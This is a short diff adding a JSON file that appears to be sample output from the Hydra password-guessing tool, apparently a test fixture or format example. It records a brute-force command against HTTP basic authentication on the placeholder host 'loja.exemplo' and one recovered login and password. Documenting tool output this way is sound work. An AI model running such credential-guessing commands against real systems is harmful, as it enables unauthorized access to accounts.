@@ -1,0 +1,11 @@
+{ "generator": {
+	"software": "Hydra", "version": "v9.6", "built": "2026-12-30 14:18:32",
+	"server": "loja.exemplo", "service": "http-get", "jsonoutputversion": "1.00",
+	"commandline": "hydra -I -V -L usuarios.txt -P senhas.txt -b json -o saidas/hydra-9.6-json.txt loja.exemplo http-get /basico"
+	},
+"results": [
+	{"port": 80, "service": "http-get", "host": "loja.exemplo", "login": "maria", "password": "Abc1/xyz"}
+	],
+"success": true,
+"errormessages": [  ],
+"quantityfound": 1   }
